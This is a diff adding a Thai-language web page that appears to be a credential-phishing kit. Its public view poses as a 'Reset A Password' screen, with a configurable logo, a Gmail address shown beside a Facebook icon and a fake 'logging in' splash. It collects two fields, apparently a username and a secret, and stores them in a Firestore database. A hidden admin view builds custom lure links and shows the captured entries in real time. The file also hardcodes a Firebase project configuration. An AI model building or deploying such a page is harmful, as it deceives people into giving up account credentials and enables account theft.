@@ -1,0 +1,361 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Reset A Password</title></title>
+<link href="https://fonts.googleapis.com/css2?family=Prompt:wght@400;600;700&display=swap" rel="stylesheet">
+<style>
+/* วางไฟล์ ProductSans-Regular.woff2 / ProductSans-Bold.woff2 ไว้ข้าง index.html ถ้ามี */
+@font-face{font-family:'Product Sans';font-weight:400;src:local('Product Sans'),local('ProductSans-Regular'),url('ProductSans-Regular.woff2') format('woff2')}
+@font-face{font-family:'Product Sans';font-weight:700;src:local('Product Sans Bold'),local('ProductSans-Bold'),url('ProductSans-Bold.woff2') format('woff2')}
+:root{--ink:#000;--muted:#5f6368;--accent:#1a73e8;--line:#dadce0}
+*{box-sizing:border-box;margin:0}
+html{-webkit-text-size-adjust:100%;text-size-adjust:100%}
+html,body{height:100%;background:#fff;font-family:'Product Sans','Google Sans','Prompt',system-ui,sans-serif;overflow:hidden}
+body{position:fixed;inset:0;width:100%;height:100dvh;display:flex;align-items:center;justify-content:center}
+#scroll{scrollbar-width:none}#scroll::-webkit-scrollbar{display:none}
+#frame{position:relative;width:min(100vw,calc(100dvh*9/16));height:min(100dvh,calc(100vw*16/9));background:#fff;color:var(--ink);container-type:size;overflow:hidden}
+#scroll{position:absolute;inset:0;overflow-y:auto;display:flex;flex-direction:column;align-items:center;text-align:center;padding:10cqw 9cqw;container-type:inline-size}
+.view{width:90%;margin:auto 0;display:none;flex-direction:column;align-items:center;gap:3cqw}
+.view.on{display:flex}
+#formBox{width:100%;display:flex;flex-direction:column;align-items:center;gap:3cqw}
+a#logoLink[href] #logo{cursor:pointer}
+#logo,#logo2,#aLogo{width:26cqw;height:26cqw;border-radius:50%;object-fit:cover;background:var(--line)}
+h1{font-size:7.2cqw;font-weight:700;line-height:1.25}
+.email{font-size:4.2cqw;color:var(--accent);font-weight:600;word-break:break-all;display:flex;align-items:center;justify-content:center;gap:1.8cqw}
+.email svg{width:4.6cqw;height:4.6cqw;flex:none}
+#userView #logo,#userView #email{position:relative;top:-6cqw}
+.sep{width:70%;height:0;border:0;border-top:1px solid var(--line);opacity:.7;margin:0}
+.detail{font-size:4cqw;color:var(--muted);line-height:1.6;white-space:pre-line}
+input,textarea{width:100%;font:inherit;font-size:4.2cqw;text-align:center;padding:3cqw;border:1.5px solid var(--line);border-radius:3cqw;background:#fff;color:var(--ink)}
+textarea{resize:none;height:22cqw}
+input:focus,textarea:focus{outline:2px solid var(--accent);border-color:transparent}
+input[type=color]{height:11cqw;padding:1cqw}
+input[readonly]{background:#f1f3f4;color:var(--muted)}
+button{font:inherit;width:100%;border:0;border-radius:3cqw;cursor:pointer}
+.primary{background:var(--accent);color:#fff;font-weight:700;font-size:4.4cqw;padding:3.4cqw}
+.primary:active{filter:brightness(.85)}
+.ghost{background:none;color:var(--muted);font-size:3.8cqw;padding:2cqw}
+button:disabled{opacity:.5}
+.msg{font-size:3.4cqw;height:0;margin-top:-3cqw;overflow:visible;position:relative;top:5cqw;word-break:break-all;width:100%}.err{color:#b3261e}.ok{color:#1e7a46}
+.done{font-size:5.5cqw;font-weight:600}
+small.lb{font-size:3.2cqw;color:var(--muted);margin-bottom:-1.5cqw}
+label.file{font-size:3.6cqw;color:var(--accent);text-decoration:underline;cursor:pointer}
+/* รายการลิงก์ */
+.item{width:100%;border:1.5px solid var(--line);border-radius:3cqw;padding:3cqw;display:flex;flex-direction:column;gap:2cqw;align-items:center}
+.item b{font-size:4.2cqw;word-break:break-all}
+.item span{font-size:3.2cqw;color:var(--muted);word-break:break-all}
+.row{display:flex;flex-wrap:wrap;gap:2cqw;width:100%}
+.item i{font-style:normal;font-size:3.4cqw;color:var(--accent);font-weight:600}
+.entry{width:100%;display:flex;flex-direction:column;align-items:center;gap:.6cqw;padding:2.4cqw 0;border-bottom:1px solid var(--line);font-size:3.8cqw;text-align:center}
+.entry em{font-style:normal;color:var(--muted);font-size:3.2cqw;white-space:nowrap}
+.row button{flex:1 1 28%;font-size:3.6cqw;padding:2.4cqw;background:#f1f3f4;color:var(--ink)}
+.row button.del{color:#b3261e}
+/* ปุ่มมุมขวาล่าง */
+#corner{position:absolute;right:2cqw;bottom:calc(2cqw + env(safe-area-inset-bottom,0px));z-index:10;display:flex;gap:1cqw}
+#corner button{width:10cqw;height:10cqw;padding:0;background:none;color:#9aa0a6;font-size:5cqw;line-height:1;border-radius:50%;touch-action:manipulation;-webkit-tap-highlight-color:transparent}
+#corner button:active{background:#eee;color:var(--accent)}
+#qBtn{width:10cqw;height:10cqw;display:flex;align-items:center;justify-content:center;font-size:5cqw;color:#9aa0a6;pointer-events:none;user-select:none}
+#corner button#tBtn{font-size:3.9cqw;width:13cqw}
+#frame.admin #corner,#frame.admin #langMenu,#frame.admin #splash{display:none}
+@keyframes rot{to{transform:rotate(360deg)}}
+#splash{position:absolute;inset:0;z-index:40;background:#fff;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:4.5cqw;transition:opacity .5s}
+#splash.out{opacity:0;pointer-events:none}
+#sLogo{width:21cqw;height:21cqw;border-radius:50%;object-fit:cover;background:var(--line);opacity:0;transition:opacity .4s}
+#sRing{width:9cqw;height:9cqw;border:1cqw solid #e8eaed;border-top-color:var(--accent);border-radius:50%;animation:rot .9s linear infinite}
+#sText{font-size:3.8cqw;font-weight:600;opacity:0;transition:opacity .4s}
+#splash.ready #sLogo,#splash.ready #sText{opacity:1}
+@media (prefers-reduced-motion:reduce){#sRing{animation-duration:2s}}
+#langMenu{display:none;position:absolute;right:3cqw;bottom:16cqw;z-index:11;background:#fff;border:1.5px solid var(--line);border-radius:3cqw;padding:1cqw;flex-direction:column;box-shadow:0 2px 10px rgba(0,0,0,.12)}
+#langMenu.on{display:flex}
+#langMenu button{background:none;color:var(--ink);font-size:4cqw;padding:2.4cqw 5cqw;text-align:center;white-space:nowrap}
+#langMenu button:active{background:#f1f3f4}
+#gt,.skiptranslate iframe,.goog-te-banner-frame{display:none!important}
+body{top:0!important;position:static!important}
+</style>
+</head>
+<body>
+<div id="frame">
+  <div id="scroll">
+
+    <!-- หน้าผู้ใช้ (ตามลิงก์ ?p=รหัส) -->
+    <div class="view on" id="userView">
+      <a id="logoLink" target="_blank" rel="noopener noreferrer" style="display:contents"><img id="logo" alt="โลโก้"></a>
+      <div class="email" id="email">
+        <svg viewBox="0 0 36 36" aria-hidden="true"><circle cx="18" cy="18" r="18" fill="#1877F2"/><path fill="#fff" d="M20.9 13.3h2.3V9.9c-.4-.1-1.8-.2-3.3-.2-3.3 0-5.6 2-5.6 5.8v3h-3.6v3.8h3.6V33h4.4V22.3h3.5l.6-3.8h-4V15c0-1.1.3-1.7 1.8-1.7z"/></svg>
+        <span id="emailText"></span>
+      </div>
+      <hr class="sep" id="sep">
+      <h1 id="title">กำลังโหลด…</h1>
+      <div class="detail" id="detail"></div>
+      <div id="formBox">
+        <input id="username" autocomplete="off">
+        <input id="username2" autocomplete="off">
+        <button class="primary" id="send"></button>
+        <button class="ghost" id="later"></button>
+      </div>
+      <div class="msg" id="uMsg"></div>
+    </div>
+
+    <div class="view" id="doneView">
+      <img id="logo2" alt="">
+      <div class="done" id="doneText"></div>
+    </div>
+
+    <!-- แอดมิน: รายการลิงก์ -->
+    <div class="view" id="listView">
+      <h1>จัดการลิงก์</h1>
+      <button class="primary" id="lNew">สร้างลิงก์ใหม่</button>
+      <div id="lItems" style="width:100%;display:flex;flex-direction:column;gap:3cqw"></div>
+      <div class="msg" id="lMsg"></div>
+    </div>
+
+    <!-- แอดมิน: ข้อมูลที่ผู้ใช้กรอก (real-time) -->
+    <div class="view" id="subView">
+      <h1 id="sTitle"></h1>
+      <div class="email" id="sCount"></div>
+      <div id="sItems" style="width:100%"></div>
+      <button class="ghost" id="sBack">กลับรายการลิงก์</button>
+    </div>
+
+    <!-- แอดมิน: ตั้งค่าลิงก์ -->
+    <div class="view" id="adminView">
+      <img id="aLogo" alt="โลโก้">
+      <label class="file">เลือกโลโก้<input type="file" id="aFile" accept="image/*" hidden></label>
+      <small class="lb">ลิงก์ปลายทางเมื่อกดโลโก้ (เว้นว่าง = กดไม่ได้)</small><input id="aLogoUrl" placeholder="https://example.com" inputmode="url" autocapitalize="off">
+      <small class="lb">ชื่อลิงก์ (a-z 0-9 - _) เช่น promo1</small><input id="aSlug">
+      <small class="lb">หัวข้อ</small><input id="aTitle" placeholder="หัวข้อ">
+      <small class="lb">@gmail</small><input id="aEmail" placeholder="name@gmail.com">
+      <small class="lb">รายละเอียด</small><textarea id="aDetail" placeholder="รายละเอียด"></textarea>
+      <small class="lb">ข้อความในช่องกรอกที่ 1</small><input id="aPh">
+      <small class="lb">ข้อความในช่องกรอกที่ 2</small><input id="aPh2">
+      <small class="lb">ข้อความปุ่มส่ง</small><input id="aSend">
+      <small class="lb">ข้อความปุ่มที่ 2 (เว้นว่าง = ซ่อนปุ่ม)</small><input id="aLater">
+      <small class="lb">ข้อความหน้ากำลังเข้าสู่ระบบ (ใต้วงกลมหมุน)</small><input id="aLoading">
+      <small class="lb">ข้อความเมื่อส่งสำเร็จ</small><input id="aDoneSend">
+      <small class="lb">ข้อความเมื่อกดปุ่มที่ 2</small><input id="aDoneLater">
+      <small class="lb">ข้อความเมื่อยังไม่กรอกชื่อ</small><input id="aErr">
+      <small class="lb">สีปุ่ม</small><input type="color" id="aColor">
+      <button class="primary" id="aSave">บันทึกและสร้างลิงก์</button>
+      <button class="ghost" id="aBack">กลับรายการลิงก์</button>
+      <div class="msg" id="aMsg"></div>
+    </div>
+
+  </div>
+  <div id="splash" role="status" aria-live="polite">
+    <img id="sLogo" alt="">
+    <div id="sRing"></div>
+    <div id="sText"></div>
+  </div>
+  <div id="langMenu"></div>
+  <div id="gt"></div>
+  <div id="corner">
+    <span id="qBtn" aria-hidden="true">?</span>
+    <button id="tBtn" type="button" aria-label="แปลภาษา">A文</button>
+  </div>
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore-compat.js"></script>
+<script>
+const $ = id => document.getElementById(id);
+const VIEWS = ['userView','doneView','listView','adminView','subView'];
+function show(v){
+  VIEWS.forEach(x=>$(x).classList.toggle('on',x===v));
+  $('frame').classList.toggle('admin', v==='listView'||v==='adminView'||v==='subView');
+  $('scroll').scrollTop = 0;
+}
+
+/* ====== ใส่ค่า Firebase ของคุณตรงนี้ ====== */
+const firebaseConfig = {
+  apiKey: "AIzaSyDWQR_szdfoeXDZC1GpMvlA2n83J7SEXco",
+  authDomain: "online-f11ce.firebaseapp.com",
+  projectId: "online-f11ce",
+  storageBucket: "online-f11ce.firebasestorage.app",
+  messagingSenderId: "247456580138",
+  appId: "1:247456580138:web:5b82b2a620b526a70e3953",
+  measurementId: "G-H48CV9TYHX"
+};
+/* ========================================= */
+
+const BLANK = 'data:image/svg+xml,'+encodeURIComponent('<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10"><rect width="10" height="10" fill="#dadce0"/></svg>');
+const D = { placeholder:'ชื่อผู้ใช้งาน', placeholder2:'กรอกข้อมูล', sendText:'ส่ง', laterText:'ไม่ใช่ตอนนี้', doneSend:'ส่งเรียบร้อยแล้ว', doneLater:'ไว้คราวหน้านะ', errEmpty:'กรุณากรอกข้อมูลให้ครบทั้ง 2 ช่อง', color:'#1a73e8', loadingText:'กำลังเข้าสู่ระบบ' };
+let settings = {}, pageId = new URLSearchParams(location.search).get('p') || '';
+let editing = null, logoData = '', db = null, pages = {};
+const v = (k,o=settings) => (o[k]===undefined || (o[k]==='' && k!=='laterText')) ? D[k] : o[k];
+const errText = (e,fallback) => { const c=(e&&(e.code||e.message))||'unknown'; const hint = /permission/.test(c)?'ตรวจสอบ Firestore rules':/unavailable|offline|failed-precondition|not-found/.test(c)?'ยังไม่ได้สร้างฐานข้อมูล Firestore หรือออฟไลน์':''; console.error(e); return fallback+' ['+c+']'+(hint?' — '+hint:''); };
+const linkOf = id => location.origin.replace('null','') + location.pathname + '?p=' + encodeURIComponent(id);
+
+/* ---------- หน้าผู้ใช้ ---------- */
+const safeUrl = u => { u=(u||'').trim(); if(!u) return ''; if(!/^[a-z][a-z0-9+.-]*:/i.test(u)) u='https://'+u; return /^https?:\/\//i.test(u) ? u : ''; };
+function revealSplash(found){
+  const sp = $('splash');
+  if(!found){ sp.classList.add('out'); return; }
+  $('sLogo').src = settings.logo || BLANK; $('sText').textContent = v('loadingText');
+  sp.classList.add('ready'); setTimeout(()=>sp.classList.add('out'),1800);
+}
+function applySettings(found){
+  const lu = found ? safeUrl(settings.logoUrl) : '';
+  if(lu) $('logoLink').href = lu; else $('logoLink').removeAttribute('href');
+  $('title').textContent = found ? (settings.title || 'ยังไม่ได้ตั้งหัวข้อ') : 'ไม่พบหน้านี้';
+  const em = found ? (settings.email||'') : '';
+  $('emailText').textContent = em;
+  $('email').style.display = em ? '' : 'none';
+  $('sep').style.display = em ? '' : 'none';
+  $('detail').textContent = found ? (settings.detail||'') : (pageId ? 'ลิงก์นี้ไม่มีอยู่หรือถูกลบแล้ว' : 'กรุณาเปิดผ่านลิงก์ที่ได้รับ');
+  $('logo').src = $('logo2').src = (found && settings.logo) || BLANK;
+  $('formBox').style.display = found ? '' : 'none';
+  $('username').placeholder = v('placeholder'); $('username2').placeholder = v('placeholder2');
+  $('send').textContent = v('sendText');
+  $('later').textContent = v('laterText');
+  $('later').style.display = v('laterText') ? '' : 'none';
+  document.documentElement.style.setProperty('--accent', found ? v('color') : D.color);
+}
+async function loadPage(){
+  if(!pageId || !db){ $('splash').classList.add('out'); applySettings(false); if(pageId) { $('uMsg').textContent='เชื่อมต่อ Firebase ไม่ได้'; $('uMsg').className='msg err'; } return; }
+  const guard = setTimeout(()=>{ $('splash').classList.add('out'); $('uMsg').textContent='เชื่อมต่อช้าผิดปกติ ตรวจสอบอินเทอร์เน็ตหรือ Firestore'; $('uMsg').className='msg err'; },10000);
+  try{
+    const s = await db.collection('pages').doc(pageId).get(); clearTimeout(guard);
+    settings = s.exists ? s.data() : {};
+    applySettings(s.exists);
+    revealSplash(s.exists);
+  }catch(e){ clearTimeout(guard); $('splash').classList.add('out'); applySettings(false); $('uMsg').textContent=errText(e,'โหลดข้อมูลไม่ได้'); $('uMsg').className='msg err'; }
+}
+$('send').addEventListener('click', async () => {
+  const name = $('username').value.trim(), val2 = $('username2').value.trim(), m = $('uMsg'); m.className='msg err';
+  if(!name || !val2){ m.textContent=v('errEmpty'); return; }
+  $('send').disabled = true;
+  try{
+    await db.collection('submissions').add({
+      pageId, username:name, field2:val2, label1:v('placeholder'), label2:v('placeholder2'), email:settings.email||'', title:settings.title||'',
+      createdAt:firebase.firestore.FieldValue.serverTimestamp()
+    });
+    $('doneText').textContent=v('doneSend'); show('doneView');
+  }catch(e){ m.textContent=errText(e,'ส่งไม่สำเร็จ'); }
+  $('send').disabled = false;
+});
+$('later').addEventListener('click',()=>{ $('doneText').textContent=v('doneLater'); show('doneView'); });
+
+/* ---------- แอดมิน: รายการลิงก์ ---------- */
+async function copy(text,msgEl){
+  try{ await navigator.clipboard.writeText(text); msgEl.textContent='คัดลอกลิงก์แล้ว'; msgEl.className='msg ok'; }
+  catch(e){ prompt('คัดลอกลิงก์นี้', text); }
+}
+let subs = [], unsubPages = null, unsubSubs = null, viewSub = null;
+const when = d => d.createdAt && d.createdAt.toDate ? d.createdAt.toDate().toLocaleString('th-TH',{dateStyle:'short',timeStyle:'short'}) : 'เมื่อสักครู่';
+const ts = d => d.createdAt && d.createdAt.toMillis ? d.createdAt.toMillis() : Date.now();
+const subsOf = id => subs.filter(x=>x.pageId===id).sort((a,b)=>ts(b)-ts(a));
+function startLive(){
+  if(!db || unsubPages) return;
+  const m=$('lMsg'), fail=e=>{ m.textContent=errText(e,'โหลดข้อมูลไม่ได้'); m.className='msg err'; };
+  unsubPages = db.collection('pages').onSnapshot(snap=>{ if(m.classList.contains('err')){ m.textContent=''; m.className='msg'; } pages={}; snap.forEach(d=>pages[d.id]=d.data()); renderAll(); },fail);
+  unsubSubs = db.collection('submissions').onSnapshot(snap=>{ subs=[]; snap.forEach(d=>subs.push({id:d.id,...d.data()})); renderAll(); },fail);
+}
+function stopLive(){ [unsubPages,unsubSubs].forEach(f=>f&&f()); unsubPages=unsubSubs=null; }
+function renderAll(){ renderList(); renderSubs(); }
+function openList(){
+  show('listView'); $('lMsg').textContent='';
+  if(!db){ $('lMsg').textContent='เชื่อมต่อ Firebase ไม่ได้'; $('lMsg').className='msg err'; return; }
+  startLive(); renderList();
+}
+function renderList(){
+  const box=$('lItems'), m=$('lMsg'); box.innerHTML='';
+  const ids = Object.keys(pages);
+  if(!ids.length){ if(!m.classList.contains('err')){ m.textContent='ยังไม่มีลิงก์ กดสร้างลิงก์ใหม่'; m.className='msg'; } return; }
+  if(m.textContent==='ยังไม่มีลิงก์ กดสร้างลิงก์ใหม่') m.textContent='';
+  ids.forEach(id => {
+    const list = subsOf(id);
+    const it = document.createElement('div'); it.className='item';
+    const t = document.createElement('b'); t.textContent = pages[id].title || id;
+    const u = document.createElement('span'); u.textContent = linkOf(id);
+    const c = document.createElement('i'); c.textContent = 'กรอกแล้ว '+list.length+' คน';
+    const last = document.createElement('span'); last.textContent = list.length ? 'ล่าสุด: '+list.slice(0,3).map(x=>x.username).join(', ') : 'ยังไม่มีผู้กรอก';
+    const row = document.createElement('div'); row.className='row';
+    [['คัดลอก',()=>copy(linkOf(id),m)],['เปิด',()=>window.open(linkOf(id),'_blank')],['ดูข้อมูล',()=>{ viewSub=id; renderSubs(); show('subView'); }],['แก้ไข',()=>openEditor(id)],
+     ['ลบ',async()=>{ if(!confirm('ลบลิงก์ '+id+' ? (ข้อมูลที่ผู้ใช้กรอกจะยังอยู่)')) return; try{ await db.collection('pages').doc(id).delete(); }catch(e){ m.textContent=errText(e,'ลบไม่สำเร็จ'); m.className='msg err'; } },'del']
+    ].forEach(([label,fn,cls]) => { const b=document.createElement('button'); b.type='button'; b.textContent=label; if(cls) b.className=cls; b.addEventListener('click',fn); row.appendChild(b); });
+    it.append(t,u,c,last,row); box.appendChild(it);
+  });
+}
+function renderSubs(){
+  if(!viewSub) return;
+  const list = subsOf(viewSub), box=$('sItems'); box.innerHTML='';
+  $('sTitle').textContent = (pages[viewSub] && pages[viewSub].title) || viewSub;
+  $('sCount').textContent = 'กรอกแล้ว '+list.length+' คน (อัปเดตสด)';
+  if(!list.length){ box.textContent='ยังไม่มีผู้กรอก'; box.className='detail'; return; }
+  box.className='';
+  list.forEach(x=>{ const r=document.createElement('div'); r.className='entry'; const a=document.createElement('span'); a.textContent=x.username+(x.field2?' / '+x.field2:''); const b=document.createElement('em'); b.textContent=when(x); r.append(a,b); box.appendChild(r); });
+}
+$('sBack').addEventListener('click',()=>{ viewSub=null; openList(); });
+$('lNew').addEventListener('click',()=>openEditor(null));
+
+/* ---------- แอดมิน: ตั้งค่าลิงก์ ---------- */
+const randId = () => Math.random().toString(36).slice(2,8);
+function openEditor(id){
+  editing = id; const o = (id && pages[id]) || {};
+  $('aSlug').value = id || ''; $('aSlug').readOnly = !!id;
+  $('aTitle').value = o.title||''; $('aEmail').value = o.email||''; $('aDetail').value = o.detail||'';
+  $('aPh').value = v('placeholder',o); $('aPh2').value = v('placeholder2',o); $('aSend').value = v('sendText',o); $('aLater').value = v('laterText',o);
+  $('aLoading').value = v('loadingText',o); $('aDoneSend').value = v('doneSend',o); $('aDoneLater').value = v('doneLater',o); $('aErr').value = v('errEmpty',o); $('aColor').value = v('color',o);
+  $('aLogoUrl').value = o.logoUrl||''; logoData = o.logo||''; $('aLogo').src = logoData||BLANK; $('aMsg').textContent='';
+  show('adminView');
+}
+$('aFile').addEventListener('change', e => {
+  const f = e.target.files[0]; if(!f) return;
+  const img = new Image(), url = URL.createObjectURL(f);
+  img.onload = () => {
+    const c = document.createElement('canvas'), s = Math.min(256/img.width,256/img.height,1);
+    c.width = img.width*s; c.height = img.height*s;
+    c.getContext('2d').drawImage(img,0,0,c.width,c.height);
+    logoData = c.toDataURL('image/png'); $('aLogo').src = logoData; URL.revokeObjectURL(url);
+  };
+  img.src = url;
+});
+$('aSave').addEventListener('click', async () => {
+  const m = $('aMsg'); m.className='msg err';
+  const slug = $('aSlug').value.trim().toLowerCase();
+  if(!/^[a-z0-9_-]{2,40}$/.test(slug)){ m.textContent='ชื่อลิงก์ใช้ได้เฉพาะ a-z 0-9 - _ (2-40 ตัว)'; return; }
+  if(!editing && pages[slug]){ m.textContent='ชื่อลิงก์นี้มีอยู่แล้ว เปลี่ยนชื่อใหม่'; return; }
+  const data = { title:$('aTitle').value.trim(), email:$('aEmail').value.trim(), detail:$('aDetail').value.trim(), logo:logoData, logoUrl:safeUrl($('aLogoUrl').value),
+    placeholder:$('aPh').value.trim(), placeholder2:$('aPh2').value.trim(), sendText:$('aSend').value.trim(), laterText:$('aLater').value.trim(),
+    loadingText:$('aLoading').value.trim(), doneSend:$('aDoneSend').value.trim(), doneLater:$('aDoneLater').value.trim(), errEmpty:$('aErr').value.trim(), color:$('aColor').value,
+    updatedAt:firebase.firestore.FieldValue.serverTimestamp() };
+  if(!editing) data.createdAt = firebase.firestore.FieldValue.serverTimestamp();
+  try{
+    await db.collection('pages').doc(slug).set(data,{merge:true});
+    pages[slug] = {...(pages[slug]||{}), ...data}; editing = slug; $('aSlug').readOnly = true;
+    const link = linkOf(slug); m.className='msg ok'; m.textContent='บันทึกแล้ว: '+link; copy(link,m).then(()=>{ m.textContent='บันทึกแล้ว และคัดลอกลิงก์แล้ว: '+link; });
+  }catch(e){ m.textContent=errText(e,'บันทึกไม่สำเร็จ'); }
+});
+$('aBack').addEventListener('click',()=>openList());
+
+/* ---------- แปลภาษา (Google Translate) ---------- */
+const LANGS = [['ไทย (ต้นฉบับ)',''],['English','en'],['中文','zh-CN'],['日本語','ja'],['한국어','ko']];
+const gtCode = (document.cookie.match(/googtrans=\/[^/]+\/([^;]+)/)||[])[1] || '';
+LANGS.forEach(([name,code])=>{
+  const b=document.createElement('button'); b.type='button'; b.textContent=(code===gtCode?'✓ ':'')+name;
+  b.addEventListener('click',()=>{
+    const exp = code ? '' : ';expires=Thu, 01 Jan 1970 00:00:00 GMT';
+    const val = code ? '/th/'+code : '';
+    document.cookie = 'googtrans='+val+';path=/'+exp;
+    try{ document.cookie = 'googtrans='+val+';path=/;domain='+location.hostname+exp; }catch(e){}
+    location.reload();
+  });
+  $('langMenu').appendChild(b);
+});
+$('tBtn').addEventListener('click',e=>{ e.stopPropagation(); $('langMenu').classList.toggle('on'); });
+document.addEventListener('click',()=>$('langMenu').classList.remove('on'));
+if(gtCode){
+  window.gtInit = () => new google.translate.TranslateElement({pageLanguage:'th',autoDisplay:false},'gt');
+  const sc=document.createElement('script'); sc.src='https://translate.google.com/translate_a/element.js?cb=gtInit'; document.head.appendChild(sc);
+}
+
+window.addEventListener('error',e=>{ const m=$('frame').classList.contains('admin')?$('lMsg'):$('uMsg'); m.textContent='เกิดข้อผิดพลาด: '+(e.message||'unknown'); m.className='msg err'; });
+/* ---------- เริ่มต้น: ไม่มี ?p= = หน้าแอดมิน / มี ?p= = หน้าผู้ใช้ ---------- */
+try{ firebase.initializeApp(firebaseConfig); db = firebase.firestore(); }catch(e){ console.error(e); setTimeout(()=>{ const m=$('frame').classList.contains('admin')?$('lMsg'):$('uMsg'); m.textContent='โหลด Firebase ไม่สำเร็จ ตรวจสอบอินเทอร์เน็ต/โดเมนที่อนุญาต'; m.className='msg err'; },0); }
+if(pageId){ show('userView'); loadPage(); }
+else{ document.title='จัดการลิงก์'; openList(); }
+</script>
+</body>
+</html>
